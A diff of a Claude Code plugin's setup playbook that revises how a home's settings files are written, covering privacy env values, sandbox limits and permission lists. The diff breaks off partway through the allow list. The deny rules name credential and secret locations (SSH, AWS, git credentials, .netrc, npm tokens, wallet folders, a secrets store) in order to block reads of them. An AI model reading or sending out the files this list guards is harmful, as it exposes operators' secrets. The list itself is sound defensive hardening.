@@ -1,59 +1,67 @@
 # Settings (Step 7)
 
-Write project settings so the plugin auto-loads on subsequent launches AND the **always-on core** MCP tools are pre-granted (no per-call confirm prompts). Pack-gated tools are NOT granted here — they land in `permissions.allow` only when the matching `configure-skills` walk runs (Step 8 inline or `/agentlayer:configure-skills` later).
+The home's settings make the plugin auto-load on later launches, protect the home, and pre-grant the **always-on core** MCP tools. Pack-gated tools are NOT granted here: they land in `permissions.allow` only when the matching `configure-skills` walk runs (Step 8 inline or `/agentlayer:configure-skills` later).
 
-- `$HOME_DIR/.claude/settings.json` ← JSON below.
+**You write only what depends on the operator's answers; the plugin writes the rest.** In this order:
+
+1. **The answers**, merged by hand into the two files:
+   - `$HOME_DIR/.claude/settings.json`: `$schema` (`https://json.schemastore.org/claude-code-settings.json`) and `model`, the operator's explicit Step 6c answer (`"opus"` or `"fable"`), which on re-init replaces the prior value. It is their choice, so nothing else ever fills it.
+   - `$HOME_DIR/.claude/settings.local.json`: the keys listed at the end of this playbook.
+
+   Either file may exist already (a re-init, or a home that was a project): `Read` it first (`{}` if absent), union lists, keep every existing value but `model` and `enabledPlugins`, never touch `hooks` (the plugin's come from its own manifest, and a copy here would fire twice), and `Write` the whole JSON back.
+2. **The baseline**, with one call: `run_upgrade` with `{ baseline: true }`. It runs outside the sandbox and writes everything below that the home lacks, the status line and the `.gitignore` included, after backing both files up. Never write any of it by hand.
+3. **Read its report.** `ok: true` is done. Show the operator, word for word, every line of `manual`, the lines of `changes` that name their own settings (each says how to keep theirs), and, when a settings file existed before, `restore` in a fenced block. On `ok: false`, show its `stderr`, fix what it names, and call it again. When the tool isn't available, as in a first init from Codex, whose server Step 7c registers, run `bun "$PLUGIN_ROOT/skills/init/scripts/home-baseline.ts" --home "$HOME_DIR" --write` yourself; when the shell can't write `.claude/`, hand the operator the same line for their own terminal, in a `( … )` with both real paths.
 
 **Two files, split by owner.** `settings.json` travels with the home (history commits it, a synced folder copies it, a seed carries its grants), so it holds the agent's policy and defaults: entries correct unchanged for a teammate on the same OS with another username and plugin install. `settings.local.json` is this machine's: the status line command (it names this checkout), the plugin's enable entry (it names the marketplace this machine installed from), grants for folders outside the home, and personal overrides. Claude Code reads the two as one (lists combine, a local value wins), so nothing is lost by the split, and whatever the operator adds to either file keeps working.
 
-**`plansDirectory` — unify plan-mode with reports.** Claude Code writes plan-mode artefacts to the path in `plansDirectory` (default `./.claude/plans`). The agent's `self-review` skill also writes code-change plans under `<REPORTS_ROOT>/plans/`, so we point the harness at the same folder — one home for every plan. Compute it from the reports path resolved in Step 7: `./reports/plans` when `REPORTS_ROOT` is the default under `$HOME_DIR`, `./<path>/plans` when it is elsewhere inside the home, and **no key at all** when it is outside the home: Claude Code keeps its default when the path resolves outside the project, so an absolute value would do nothing. **Preserve any pre-existing value**: if the project `settings.json` already has a `plansDirectory`, omit the key from the scaffold and let the deep-merge below keep the operator's choice. (Note: `self-review`'s age-sweep filters to its own plans by frontmatter `skill: self-review`, so raw plan-mode dumps sharing the folder are ignored — see that skill.)
+**`plansDirectory` puts plan-mode artefacts beside the agent's own plans.** Claude Code writes them to this folder (`./.claude/plans` by default), and `self-review` writes code-change plans under `<REPORTS_ROOT>/plans/`, so the script points both at one place: `./reports/plans`, or the `plans` folder of a reports root elsewhere inside the home. It sets nothing for a root outside the home, where Claude Code ignores the key. (`self-review`'s age-sweep filters to its own plans by frontmatter `skill: self-review`, so raw plan-mode dumps sharing the folder are ignored.)
 
-**`bashEditDiffEnabled` — see what Bash edited.** Under auto mode Claude Code routes file edits through the Bash tool, which hides the diff the Edit tool would have shown. This setting (Claude Code 2.1.269+) attaches a diff of the files a Bash command changed to that command's result, so a scripted edit stays reviewable in the transcript. Written when the operator's user-global settings don't set it.
+**The home carries its whole baseline itself.** Everything below is written into the home's own files, whatever `~/.claude/settings.json` says: that file is never read to decide it, and a key it already sets is written here too. A home is then as protected on a machine whose user settings are empty, later change, or belong to someone else, and a seed or a synced copy arrives complete. Claude Code still reads the user settings under the home's, so what the operator set there keeps adding to the home (lists combine), and nothing depends on it.
 
-**`idleCompaction` — always written, never gap-filled.** Claude Code compacts a long conversation while the session sits idle, before the prompt cache expires, so a session you step away from comes back as a summary instead of its full transcript. `idleCompaction` = `false` turns that off; auto-compact when the context fills still runs. It goes in `settings.json` whatever the global settings say, and an existing value in either home file is the operator's and is kept. Upgrade reconciles the key on every run through `home-baseline.ts`, which reads the value from this paragraph.
+**An existing home value is the operator's and is kept,** in either home file. A deny they want off moves to `ask` or `allow`, a grant to `ask` or `deny`, and an ask to `deny` alone: it is the one gate auto mode can't approve past, so it outlives a move to `allow`. A value changes in place (`"sandbox": { "enabled": false }`, a smaller `autoCompactWindow`): a deleted one comes back, since every upgrade makes the same call. The script (`skills/init/scripts/claude-baseline.ts`) reads every block below from this file, so this is where the baseline changes. Two values are the plugin's to replace: a Haiku-tier model an earlier release wrote (`RETIRED_HAIKU` in `claude-baseline.ts`), and `CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC`, which is deleted.
 
-**`enableArtifact` — always written, never gap-filled.** Claude Code's Artifact tool publishes an HTML page, plan or proposal to claude.ai, and its guidance tells the model to publish finished work there and to write the page without its `<html>`, `<head>` and `<body>`, so the copy left in the home doesn't open cleanly from disk. A home keeps its work as files: reports, plans and pages are written under the home, opened locally and tracked by its history. `enableArtifact` = `false` turns the Artifact tool and its guidance off for sessions in this home. It goes in `settings.json` whatever the global settings say, and an existing value in either home file is the operator's and is kept. Project settings can only turn Artifacts off, so an operator who wants them back changes the value to `true` rather than deleting the key, which upgrade would put back. Upgrade reconciles the key on every run through `home-baseline.ts`, which reads the value from this paragraph.
-
-**Fill hardening gaps the operator's user-global settings don't cover.** The agent ships a baseline of security + quality defaults (denies, sandbox, retention, render). Most operators won't have these in their user-global `~/.claude/settings.json` — for them, init must write the baseline into project settings so the protection is actually in effect. Operators who *do* already have these globally shouldn't get the same keys duplicated into the project — global already covers them, and re-writing them in project is redundant churn.
-
-**Logic: gap-fill, not mirror.** Before writing the scaffold, `Read` `~/.claude/settings.json` (treat as empty `{}` if absent). For each baseline key below, check whether the operator already has it globally. If global covers it, **omit the key from the project scaffold** — inheritance handles it. If global does not cover it, **write the baseline value into the project scaffold**. Each `env.*` key is gap-filled independently. Upgrade re-runs the test for `permissions.deny` and `sandbox` on every run (`home-baseline.ts`), so a home whose global coverage later disappears gets the baseline back.
-
-| Project-scaffold key | Baseline value to write when global is missing it | "Already covered" test against global |
-|---|---|---|
-| `cleanupPeriodDays` | `99999` | Any non-empty `cleanupPeriodDays` set globally |
-| `bashEditDiffEnabled` | `true` | Global `bashEditDiffEnabled` set to any boolean |
-| `env.CLAUDE_CODE_NO_FLICKER` | `"1"` | Global `env.CLAUDE_CODE_NO_FLICKER` set to any truthy string |
-| `permissions.deny` | The full deny list below | Global `permissions.deny` is non-empty (any deny suggests the operator is curating their own — don't fight it) |
-| `sandbox` | The full sandbox block below | Global `sandbox.enabled === true` (sandbox is binary — if globally enabled, project doesn't need its own) |
-
-**`model` and `effortLevel` are not gap-filled.** `model` carries the operator's explicit Step 6c answer (`"opus"` or `"fable"`) and `effortLevel` is `"high"`; both are always written to the project scaffold so the home runs the same pair whatever the machine's global settings say. The Step 6c answer outranks the global setting and, on re-init, the prior project value; an existing project `effortLevel` is kept.
-
-**The Haiku-tier remap is not gap-filled either.** Claude Code sends its small background calls to the Haiku tier, and `env.ANTHROPIC_DEFAULT_HAIKU_MODEL` = `"claude-sonnet-5-5"` points that tier at Sonnet. It is always written to the project scaffold, whatever the global settings say. An existing project value is kept unless it is one an earlier release wrote (`claude-sonnet-4-6`), which is replaced. Upgrade reconciles the same key on every run through `home-baseline.ts`, which reads the value from this paragraph.
-
-**Baseline privacy `env` — always written, never gap-filled.** Four opt-outs keep Claude Code's own traffic to Anthropic down to the model calls: usage metrics, crash reports, `/feedback` (which uploads the transcript) and the session survey with its share-your-transcript follow-up. They go in `settings.json`, whatever the global settings say, so the policy travels with the home and its seeds. An existing value of any kind is the operator's and is kept. Never write `CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC`: it also turns off artifacts (so `/design` and Claude Design never appear), Remote Control and auto-updates. Upgrade reconciles these keys on every run through `home-baseline.ts`, which reads them from this block:
+Baseline values, each set when neither home file sets it:
 
 ```json
 {
-  "DISABLE_TELEMETRY": "1",
-  "DISABLE_ERROR_REPORTING": "1",
-  "DISABLE_FEEDBACK_COMMAND": "1",
-  "CLAUDE_CODE_DISABLE_FEEDBACK_SURVEY": "1"
+  "effortLevel": "high",
+  "cleanupPeriodDays": 99999,
+  "bashEditDiffEnabled": true,
+  "idleCompaction": false,
+  "enableArtifact": false,
+  "modelSettings": {
+    "claude-opus-5-6": { "autoCompactWindow": 1000000 },
+    "claude-fable-5-2": { "autoCompactWindow": 1000000 }
+  },
+  "env": {
+    "CLAUDE_CODE_NO_FLICKER": "1",
+    "ANTHROPIC_DEFAULT_HAIKU_MODEL": "claude-sonnet-5-6",
+    "DISABLE_TELEMETRY": "1",
+    "DISABLE_ERROR_REPORTING": "1",
+    "DISABLE_FEEDBACK_COMMAND": "1",
+    "CLAUDE_CODE_DISABLE_FEEDBACK_SURVEY": "1"
+  }
 }
 ```
 
+- **`cleanupPeriodDays`** keeps session transcripts, which find-session and capture read, instead of deleting them after 30 days.
+- **`bashEditDiffEnabled`** attaches a diff of the files a Bash command changed to its result. Under auto mode Claude Code routes edits through Bash, which hides the diff the Edit tool would have shown.
+- **`idleCompaction`** off: a session you step away from comes back with its full transcript instead of a summary. Auto-compact when the context fills still runs.
+- **`enableArtifact`** off: the Artifact tool publishes pages and plans to claude.ai and has the model write them without `<html>`, `<head>` and `<body>`, so the copy left in the home doesn't open cleanly from disk. A home keeps its work as files. Project settings can only turn Artifacts off, so an operator who wants them back sets it to `true` rather than deleting the key.
+- **`modelSettings`** lets the current Opus and Fable use their whole 1M window; on their own they compact near 400K. The home's value outranks the one `/autocompact` saves, which goes to the user settings, so an operator who wants another size in this home changes it here. A top-level `autoCompactWindow` in the home answers for every model, and none of these is added. Entries are per model version: a release that moves to a newer Opus or Fable adds its id here, and the older ones stay, harmless.
+- **`CLAUDE_CODE_NO_FLICKER`** draws full screen, so long sessions don't flicker.
+- **`ANTHROPIC_DEFAULT_HAIKU_MODEL`** points the Haiku tier, which Claude Code's small background calls use, at Sonnet. A release that moves it adds the old id to `RETIRED_HAIKU`.
+- **The four privacy opt-outs** keep Claude Code's own traffic to Anthropic down to the model calls: usage metrics, crash reports, `/feedback` (which uploads the transcript) and the session survey with its share-your-transcript follow-up. Never write `CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC`: it also turns off artifacts (so `/design` and Claude Design never appear), Remote Control and auto-updates.
+
+**What a home can't carry.** Claude Code reads `autoMode`, and `permissions.defaultMode` set to `auto`, only from user or managed settings (below). The credential locations its sandbox hides by default (`sandbox.credentials.preset`) and `sandbox.network.strictAllowlist` are user-level too.
+
 The bigger privacy setting lives in the operator's Claude account, not a file. On Free, Pro and Max, Anthropic trains on chats and Claude Code sessions unless the operator turns it off, and keeps them up to 5 years instead of 30 days: claude.ai → their name → Settings → Privacy → **Help improve Claude** → off (the same path in the mobile app). Team, Enterprise and API accounts aren't trained on unless the organization opts in. Step 9 reminds them.
 
-**`statusLine` — the footer, the Claude side of the Codex `[tui]` table.** The agent renders it (`src/cli.ts statusline`: model, folder, branch on line one; context bar, cost with the hourly rate, session time, and the Pro/Max rate-limit windows on line two). The command names this checkout, so it goes in `settings.local.json`, never the shared file; never type it — generate it and merge the object it prints:
-
-```bash
-bun "$PLUGIN_ROOT/src/cli.ts" statusline --setting
-```
-
-Set when absent from both home files: an operator's own `statusLine` in either is kept, and the user-level one is never touched — the home's settings outrank it in sessions started here, which is the point: this home shows its agent's footer, every other directory keeps the operator's own. A version-pinned plugin cache moves on every release, so `$upgrade` re-points the command, and the SessionStart context flags a stale one until it does. The agent rows under the prompt need no wiring: the plugin's mods draw them. A changed entry takes effect on relaunch.
+**`statusLine` is the footer, the Claude side of the Codex `[tui]` table.** The agent renders it (`src/cli.ts statusline`: model, folder, branch on line one; context bar, cost with the hourly rate, session time, and the Pro/Max rate-limit windows on line two). The command names this checkout, so it goes in `settings.local.json`, never the shared file. An operator's own `statusLine` in either home file is kept, and the user-level one is never touched: the home's settings outrank it in sessions started here, so this home shows its agent's footer and every other directory keeps the operator's own. A version-pinned plugin cache moves on every release, so each upgrade re-points it, and the SessionStart context flags a stale one until then. The agent rows under the prompt need no wiring: the plugin's mods draw them. A changed entry takes effect on relaunch.
 
 **⚠ The telemetry opt-out suppresses auto mode's built-in default.** `DISABLE_TELEMETRY` disables feature-flag fetching (as `CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC` and `DO_NOT_TRACK` do), and Claude Code only engages its built-in auto-mode default when flags are reachable — so a home carrying this env (or an operator carrying it globally) silently starts every session in Manual and drowns in static-matcher prompts, with nothing on screen saying why. This is not a reason to drop the opt-out: the printed user-settings block in the auto-mode section below carries an explicit `permissions.defaultMode: "auto"`, which bypasses the built-in default entirely and survives the flag being off. If an operator reports constant permission prompts, check this interaction first.
 
-Baseline `permissions.deny` to write when global doesn't already have a deny list. It has a **cross-platform core** plus an **OS-specific tail** (credential store + crypto-wallet dirs, which live in different places per OS). Concatenate the core with the tail selected by `$AGENT_PLATFORM` from Step 0 — never ship the macOS `~/Library/...` paths on a Windows/Linux/WSL home, where they're dead entries that protect nothing. (On native Windows, `$AGENT_PLATFORM` is `windows` and the Windows `~/AppData/...` tail below applies.)
+Baseline `permissions.deny`. It has a **cross-platform core** plus an **OS-specific tail** (credential store + crypto-wallet dirs, which live in different places per OS). The script adds the tail of the platform it runs on, since another's paths are dead entries that protect nothing.
 
 Cross-platform core (always written). The `~/.ssh`, `~/.aws`, etc. entries resolve correctly on Windows too, since Git Bash maps `~` to `%USERPROFILE%`:
 
@@ -94,16 +102,25 @@ Cross-platform core (always written). The `~/.ssh`, `~/.aws`, etc. entries resol
   "Read(~/.aws/**)",
   "Read(~/.azure/**)",
   "Read(~/.git-credentials)",
+  "Read(~/.netrc)",
   "Read(~/.docker/config.json)",
   "Read(~/.kube/**)",
   "Read(~/.npmrc)",
   "Read(~/.npm/**)",
   "Read(~/.pypirc)",
-  "Read(~/.gem/credentials)"
+  "Read(~/.gem/credentials)",
+  "Bash(pip install*)",
+  "Bash(pip3 install*)",
+  "Bash(python -m pip install*)",
+  "Bash(python3 -m pip install*)",
+  "Bash(uv pip install*--system*)",
+  "Read(//**/.state/secrets/**)",
+  "Edit(//**/.state/secrets/**)",
+  "Edit(/**/bunfig.toml)"
 ]
 ```
 
-OS-specific tail — append the block matching `$AGENT_PLATFORM`:
+OS-specific tails:
 
 `macos`:
 
@@ -142,30 +159,13 @@ OS-specific tail — append the block matching `$AGENT_PLATFORM`:
 ]
 ```
 
-For `unknown`, write the core only (no tail). The OS tail is best-effort wallet-folder coverage — names vary by app version, so don't treat absence as a guarantee.
+Any other platform gets the core only. The OS tail is best-effort wallet-folder coverage — names vary by app version, so don't treat absence as a guarantee.
 
-Baseline Python guard `permissions.deny` — **always written** (unioned with whatever the operator already has), unlike the core list above, which yields to a curated global one. A script that needs a library sends the agent to `pip install`: Homebrew's Python refuses it until someone adds `--break-system-packages`, and anything installed with `--user` into Apple's Python stays in `~/Library/Python` for good. The manual's Toolchain line routes Python through `uv run --with <packages>` instead, a throwaway environment per run, and these entries enforce it:
+**Why the `pip install` entries.** A script that needs a library sends the agent to `pip install`: Homebrew's Python refuses it until someone adds `--break-system-packages`, and anything installed with `--user` into Apple's Python stays in `~/Library/Python` for good. The manual's Toolchain line routes Python through `uv run --with <packages>` instead, a throwaway environment per run, and these entries enforce it.
 
-```json
-[
-  "Bash(pip install*)",
-  "Bash(pip3 install*)",
-  "Bash(python -m pip install*)",
-  "Bash(python3 -m pip install*)",
-  "Bash(uv pip install*--system*)"
-]
-```
+**Why the `.state/secrets` and `bunfig.toml` entries.** The Read rule gates the Read tool; `cat` and `grep` through Bash are stopped by the sandbox part every home needs, below. The Edit rule keeps the agent from writing there at all, through the Write and Edit tools and through sandboxed commands alike (Claude Code applies `Edit` deny rules to both): a line it could add would point a key at a server of its choosing. Only the operator and the plugin's own code outside the sandbox (the tool server, the `keys` and `slack auth` commands) write the store. The `bunfig.toml` rule covers the home and every folder in it: Bun reads that file, preloads included, from the folder it starts in, and the host starts the plugin's hooks and tool server in the home, outside the sandbox, so one the agent wrote there would run with the operator's rights.
 
-Baseline secrets guard — **always written**, the `deny` entry into `permissions.deny` and the `denyRead` entry into the project `sandbox.filesystem`, unioned with whatever the operator already has. A curated global list can't be relied on here: it names the folders the operator knew about when they wrote it, which may not include `.state/secrets`. The Read rule gates the Read tool and the sandbox rule gates `cat`/`grep` through Bash, so both are needed. The Edit rule keeps the agent from writing there at all, through the Write and Edit tools and through sandboxed commands alike (Claude Code applies `Edit` deny rules to both): a line it could add would point a key at a server of its choosing. Only the operator and the plugin's own code outside the sandbox (the tool server, the `keys` and `slack auth` commands) write the store. The `bunfig.toml` rule covers the home and every folder in it: Bun reads that file, preloads included, from the folder it starts in, and the host starts the plugin's hooks and tool server in the home, outside the sandbox, so one the agent wrote there would run with the operator's rights:
-
-```json
-{
-  "deny": ["Read(//**/.state/secrets/**)", "Edit(//**/.state/secrets/**)", "Edit(/**/bunfig.toml)"],
-  "denyRead": [".state/secrets"]
-}
-```
-
-Baseline `permissions.ask` — **always written** (unioned with whatever the operator already has), unlike `deny` which yields to a curated global list:
+Baseline `permissions.ask`:
 
 ```json
 [
@@ -237,7 +237,7 @@ The `defaultMode` line matters as much as the sentences: the *built-in* auto def
 }
 ```
 
-**Generate the block, don't transcribe it.** The JSON below is the source of truth, and
+**Generate the block, don't transcribe it.** The JSON above is the source of truth, and
 `skills/init/scripts/automode-block.ts` reads it from this file:
 
 ```bash
@@ -248,7 +248,8 @@ bun "<plugin root>/skills/init/scripts/automode-block.ts" --home "$HOME_DIR" \
 It prints the block with `<HOME_DIR>` substituted and writes a readable note at
 `.state/updates/automode-block.md` so the operator can open it after the session (the upgrade
 skill regenerates and re-checks that note on every run). Paste the printed output into the
-Step 9 summary verbatim.
+Step 9 summary verbatim. When it exits with an error, the operator's own settings file can't be read: put that
+message in the summary instead, and offer no block.
 
 **Substitute `<HOME_DIR>` with the home's real absolute path when printing.** The two allow sentences anchor on "an agent home named in Environment" — without the `environment` line they dangle, and any directory with a `knowledge/` tree could claim the exception. This playbook stays path-free (it ships to every home), but the printed output goes only to this operator's terminal, so interpolating their path there leaks nothing. An operator running several agent homes extends the `Agent homes:` entry with each home's path and appends one `Additional trusted repo:` line per home into the same `environment` array, rather than pasting the whole block twice; the knowledge-base exception self-scopes to the home the session started in, so listing every home does not let one agent write another agent's brain under the exception.
 
@@ -266,7 +267,7 @@ Step 9 summary verbatim.
 
 Deny + ask + allow in project scope remains the entire lever init itself has, and it's the correct one.
 
-Baseline `sandbox` block to write when global `sandbox.enabled !== true`:
+Baseline `sandbox` block. A home that already sets `sandbox.enabled`, either way, has decided: it gets only the part every home needs, as native Windows does, which has no sandbox. `failIfUnavailable` makes Claude Code refuse to start where the sandbox can't, so the script writes it on macOS alone, whose sandbox is built in. On Linux and WSL the sandbox needs `bubblewrap` and `socat`, and on some systems an AppArmor profile: once `/sandbox` shows it running, offer to set `failIfUnavailable: true` in the home by hand.
 
 ```json
 {
@@ -274,12 +275,6 @@ Baseline `sandbox` block to write when global `sandbox.enabled !== true`:
   "failIfUnavailable": true,
   "autoAllowBashIfSandboxed": true,
   "allowUnsandboxedCommands": false,
-  "filesystem": {
-    "denyRead": [".state/secrets"]
-  },
-  "credentials": {
-    "files": [{ "path": ".state/secrets", "mode": "deny" }]
-  },
   "network": {
     "allowedDomains": [
       "github.com",
@@ -296,28 +291,25 @@ Baseline `sandbox` block to write when global `sandbox.enabled !== true`:
 }
 ```
 
-The `filesystem.denyRead` directory entry is the **second** layer protecting secrets: it
-blocks `cat`/`grep` of `.state/secrets/` via the **Bash** tool, which a `permissions.deny
-Read(...)` rule does **not** cover (that gates the Read tool only). It points at the
-directory (no glob) so the OS denies it and everything under it — a `**/.state/secrets/**`
-glob would miss, because gitignore-style `**` won't descend into the `.state` dot-dir. The
-`credentials.files` entry applies the same file-read block (and is the home for env-var
-unsetting) on Claude Code v2.1.187+, and is ignored on older versions. Both the Read-tool
-and sandbox layers are needed. (Sandbox is unavailable on native Windows — there the
-Read-tool deny is the only layer; flag that secrets aren't OS-protected on Windows.)
-
-Baseline uv sandbox grants — **always written** into the project `sandbox`, merged with the
-full block above when that is written too. Claude Code combines sandbox lists across settings
-files, so they also reach a home whose sandbox is switched on globally. Without them every
-`uv run` fails with `Failed to initialize cache at ~/.cache/uv`, and its package downloads
-stop at a network prompt:
+Sandbox part every home needs, whatever it decided about the block above:
 
 ```json
 {
-  "filesystem": { "allowWrite": ["~/.cache/uv"] },
-  "network": { "allowedDomains": ["pypi.org", "files.pythonhosted.org"] }
+  "filesystem": {
+    "denyRead": [".state/secrets"],
+    "allowWrite": ["~/.cache/uv"]
+  },
+  "credentials": {
+    "files": [{ "path": ".state/secrets", "mode": "deny" }]
+  },
+  "network": {
+    "allowedDomains": ["pypi.org", "files.pythonhosted.org"]
+  }
 }
 ```
+
+- **`denyRead`** is the second layer protecting secrets: it blocks `cat`/`grep` of `.state/secrets/` through Bash, which a `Read(...)` deny doesn't cover. It names the directory (no glob), so the OS denies it and everything under it; a `**/.state/secrets/**` glob would miss, because gitignore-style `**` won't descend into the `.state` dot-dir. `credentials.files` applies the same block on Claude Code 2.1.187 and later, and is the home for env-var unsetting. Native Windows has no sandbox, so there the Read-tool deny is the only layer: flag that secrets aren't OS-protected on it.
+- **The `uv` grants** let `uv run` reach its cache and PyPI. Without them it fails with `Failed to initialize cache at ~/.cache/uv`, and its package downloads stop at a network prompt.
 
 **Reaching the code tree when it lives outside the home.** Under the convention the home is a standalone vault and repos live in a separate tree, so a session launched in the home reaches code across a directory boundary. Two grants make that work, and both are needed — they cover different tools:
 
@@ -330,143 +322,111 @@ case "$AGENT_CODE_PATH" in
 esac
 ```
 
-When `CODE_ROOT` is non-empty, add both to the `settings.local.json` write below (the path is this machine's, and both settings take a plain absolute path):
+When `CODE_ROOT` is non-empty, add both to the `settings.local.json` keys below (the path is this machine's, and both settings take a plain absolute path):
 
 - `permissions.additionalDirectories: ["<CODE_ROOT>"]` — the Read/Edit/Write tools use the permission system, not the sandbox.
 - `sandbox.filesystem.allowWrite: ["<CODE_ROOT>"]` — sandboxed Bash writes only to cwd + session temp by default, so without this `git commit`, package installs, and test runs inside a repo all fail.
 
 **Grant the code root, not the single repo.** Sibling worktrees live beside the main checkout, and an operator who splits their home's git dir (`git init --separate-git-dir`, so the vault holds only a `.git` pointer) keeps the git internals in that same tree — narrowing the path to one repo silently breaks `git add`/`git commit` on the agent's own knowledge. This grant restores exactly what a nested layout gave implicitly (everything under cwd was writable); it doesn't widen beyond it. Mention it in one line during Step 9's summary so the operator knows the code tree is writable.
 
-**Do not** touch global keys outside this baseline (`hooks`, `theme`, `verbose`, other `env.*` entries, other `permissions.allow` entries, `enabledPlugins`) — those are operator-personal, not project-security. (`statusLine` is written to the home's local file by its own rule above and never mirrored from or into the global one.) Hooks especially: plugin hooks come from `hooks/claude.json` (declared in the plugin manifest) once registered; mirroring global hooks here would double-fire.
-
-**Critical — never overwrite an existing project `settings.json`.** If `$HOME_DIR/.claude/settings.json` already exists (re-init, or the home was a pre-existing project), `Read` it first and **deep-merge** the scaffold into it. The merged JSON is what gets written back. Rules:
-
-- **Scalars** (`effortLevel`, `cleanupPeriodDays`, `plansDirectory`, `bashEditDiffEnabled`, `idleCompaction`, `enableArtifact`, `$schema`, `env.*` string values): existing project value wins. Skip the key when merging — don't replace. Exceptions: `model` — the Step 6c answer wins even over an existing project value (the operator just chose it this run); `env.ANTHROPIC_DEFAULT_HAIKU_MODEL` — an earlier release's default is replaced (see above).
-- **Arrays** (`permissions.allow`, `permissions.deny`, `permissions.ask`, `permissions.additionalDirectories`, `sandbox.network.allowedDomains`, any `allowWrite`/`denyRead` arrays): union with the operator's existing entries + dedupe. `sandbox.credentials.files` is an object-array — union + dedupe by `path`. Don't reorder or remove anything they already had.
-- **Objects** (`permissions`, `sandbox`, `sandbox.network`, `env`, `hooks`): recurse with the same rules.
-- **`hooks`**: never touch — operator-owned end-to-end. The scaffold doesn't author any hooks block.
-
-Concrete approach: `Read` the existing file (treat as `{}` if absent), build the merged object in-memory per the rules above, then `Write` the full merged JSON back. Do not invoke `jq` or shell tooling for the merge — the orchestrator has the file content already and can deep-merge cleanly without subshell escaping risks.
+Baseline `permissions.allow`:
 
 ```json
-{
-  "$schema": "https://json.schemastore.org/claude-code-settings.json",
-  "plansDirectory": "<\"./reports/plans\" (or \"./<path>/plans\" when the reports root sits elsewhere in the home) if no existing value; omit when the reports root is outside the home or a value exists>",
-  "cleanupPeriodDays": "<99999 if global doesn't set it, else omit>",
-  "bashEditDiffEnabled": "<true if global doesn't set it, else omit>",
-  "idleCompaction": "<false — always written; an existing project value is kept>",
-  "enableArtifact": "<false — always written; an existing project value is kept>",
-  "model": "<the Step 6c answer: \"opus\" or \"fable\" — always written>",
-  "effortLevel": "<\"high\" — always written; an existing project value is kept>",
-  "env": {
-    "CLAUDE_CODE_NO_FLICKER": "<\"1\" if global doesn't set it, else omit this key>",
-    "DISABLE_TELEMETRY": "<\"1\" — always written; an existing project value is kept>",
-    "DISABLE_ERROR_REPORTING": "<\"1\" — always written; an existing project value is kept>",
-    "DISABLE_FEEDBACK_COMMAND": "<\"1\" — always written; an existing project value is kept>",
-    "CLAUDE_CODE_DISABLE_FEEDBACK_SURVEY": "<\"1\" — always written; an existing project value is kept>",
-    "ANTHROPIC_DEFAULT_HAIKU_MODEL": "<\"claude-sonnet-5-5\" — always written; an existing project value is kept unless an earlier release wrote it>"
-  },
-  "sandbox": "<the uv sandbox grants above, always; merged with the full baseline sandbox block when global.sandbox.enabled !== true>",
-  "permissions": {
-    "deny": "<the Python guard above, always; plus the full baseline deny list when global has no permissions.deny>",
-    "ask": "<the full baseline ask list above — always written, unioned with any existing entries>",
-    "allow": [
-      "Bash(cat *)",
-      "Bash(date)",
-      "Bash(date *)",
-      "Bash(echo *)",
-      "Bash(find *)",
-      "Bash(git config user.email)",
-      "Bash(git config user.name)",
-      "Bash(git diff *)",
-      "Bash(git log *)",
-      "Bash(git status)",
-      "Bash(git status *)",
-      "Bash(ls)",
-      "Bash(ls *)",
-      "Bash(mkdir -p *)",
-      "Bash(readlink *)",
-      "Bash(test *)",
-      "mcp__plugin_agentlayer_agent__capture",
-      "mcp__plugin_agentlayer_agent__codex_setup",
-      "mcp__plugin_agentlayer_agent__compile_next",
-      "mcp__plugin_agentlayer_agent__compile_status",
-      "mcp__plugin_agentlayer_agent__compile_write",
-      "mcp__plugin_agentlayer_agent__dashboard",
-      "mcp__plugin_agentlayer_agent__attention_write",
-      "mcp__plugin_agentlayer_agent__briefing_facts",
-      "mcp__plugin_agentlayer_agent__history_import",
-      "mcp__plugin_agentlayer_agent__history_scan",
-      "mcp__plugin_agentlayer_agent__home_history",
-      "mcp__plugin_agentlayer_agent__knowledge_lint",
-      "mcp__plugin_agentlayer_agent__links_rewrite",
-      "mcp__plugin_agentlayer_agent__memory_prune",
-      "mcp__plugin_agentlayer_agent__note_add",
-      "mcp__plugin_agentlayer_agent__packs_status",
-      "mcp__plugin_agentlayer_agent__ping",
-      "mcp__plugin_agentlayer_agent__proposal_add",
-      "mcp__plugin_agentlayer_agent__report_write",
-      "mcp__plugin_agentlayer_agent__responsibility_clear",
-      "mcp__plugin_agentlayer_agent__responsibility_status",
-      "mcp__plugin_agentlayer_agent__responsibility_write",
-      "mcp__plugin_agentlayer_agent__run_upgrade",
-      "mcp__plugin_agentlayer_agent__seed_export",
-      "mcp__plugin_agentlayer_agent__seed_scan",
-      "mcp__plugin_agentlayer_agent__setup_worktree",
-      "mcp__plugin_agentlayer_agent__task_close",
-      "mcp__plugin_agentlayer_agent__task_create",
-      "mcp__plugin_agentlayer_agent__task_get",
-      "mcp__plugin_agentlayer_agent__task_query",
-      "mcp__plugin_agentlayer_agent__task_scan",
-      "mcp__plugin_agentlayer_agent__task_thread",
-      "mcp__plugin_agentlayer_agent__task_update",
-      "mcp__plugin_agentlayer_agent__video_frames",
-      "mcp__plugin_agentlayer_agent__media_transcribe",
-      "Skill(agentlayer:adversarial-review)",
-      "Skill(agentlayer:api-collections)",
-      "Skill(agentlayer:briefing)",
-      "Skill(agentlayer:browser-flows)",
-      "Skill(agentlayer:configure-skills)",
-      "Skill(agentlayer:dashboard)",
-      "Skill(agentlayer:engineer)",
-      "Skill(agentlayer:finances)",
-      "Skill(agentlayer:find-session)",
-      "Skill(agentlayer:flywheel)",
-      "Skill(agentlayer:attention)",
-      "Skill(agentlayer:goals)",
-      "Skill(agentlayer:guide)",
-      "Skill(agentlayer:helpdesk)",
-      "Skill(agentlayer:history)",
-      "Skill(agentlayer:humanizer)",
-      "Skill(agentlayer:itinerary)",
-      "Skill(agentlayer:knowledge-compile)",
-      "Skill(agentlayer:media)",
-      "Skill(agentlayer:mermaid)",
-      "Skill(agentlayer:mock)",
-      "Skill(agentlayer:move-in)",
-      "Skill(agentlayer:orchestrator)",
-      "Skill(agentlayer:plan-spec)",
-      "Skill(agentlayer:project)",
-      "Skill(agentlayer:release)",
-      "Skill(agentlayer:research)",
-      "Skill(agentlayer:responsibilities)",
-      "Skill(agentlayer:roadmap)",
-      "Skill(agentlayer:seed)",
-      "Skill(agentlayer:self-review)",
